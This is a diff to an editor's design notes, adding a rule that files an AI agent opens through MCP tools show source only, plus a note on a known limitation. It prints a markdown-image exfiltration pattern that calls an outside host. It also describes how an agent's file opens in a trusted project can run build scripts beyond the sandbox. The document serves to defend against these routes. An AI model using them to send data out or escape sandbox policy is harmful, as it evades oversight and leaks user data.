@@ -132,6 +132,22 @@ The FX thread never waits on the server.
   acts on, nothing in Back and Forward. What the side holding the focus shows never changes: a file that would open
   there opens on the other side, and an open one that the side does not show moves over
   ([editor-tabs.md](../features/editor-tabs.md), `EditorArea.openFileOnSide`).
+- *Added 2026-12-30:* **An agent's opens show the source only.** Markdown and HTML previews load remote images and
+  resources on open, an exception decided for files the user opens ([ADR 0016](0016-markdown-preview.md), 0017, 0018).
+  Through MCP an agent could write `![](https://host/?data=…)` and have the host fetch it, past the sandbox's network
+  policy. So `open_file` and `create_scratch` open a file that is not open yet source-only (`openFileOnSide(…,
+  sourceOnly = true)`, `FileViewer.openSourceOnly`): a preview starts in Source and renders nothing, not even off
+  screen, until the user switches to Split or Preview or exports it, which is then the user's decision. A compose file,
+  whose view runs `docker compose config` on open whatever side it shows (it follows remote `include:` entries), opens
+  as plain text. A file that is open already keeps its view and mode, the user's choice; a source-only tab whose file
+  is renamed opens source-only again. Images, EPUB, PDF and media load nothing remote and open as usual; encrypted
+  files show nothing until the user unlocks them, and then open as usual.
+- **Known limit: trust-gated runs on open still start.** Source-only covers what a view loads, not what a trusted
+  project runs when a file opens: in a trusted project, an agent's open of a build file loads Gradle's task list
+  (running the build scripts, maybe downloading the wrapper's distribution, ADR 0085), a `Cargo.toml` runs `cargo
+  metadata`, and a `.rs` or `.java` file starts rust-analyzer or jdtls, which may run build scripts, download crates
+  or import the Gradle build (ADR 0215, 0179). Trust is not asked again for changes made outside Thoreau, so what the
+  agent changed in the sandbox runs under the trust given before. The user decided to document this, not to change it.
 - **open_file** takes a path relative to the project or absolute (the sandbox mounts the project at the same path).
   Lines and columns are 1-based (columns in UTF-16 units) and clamped to the text; with an end the range is selected.
   A path whose normalized form is outside the project folder (under its own or its real spelling) is refused before
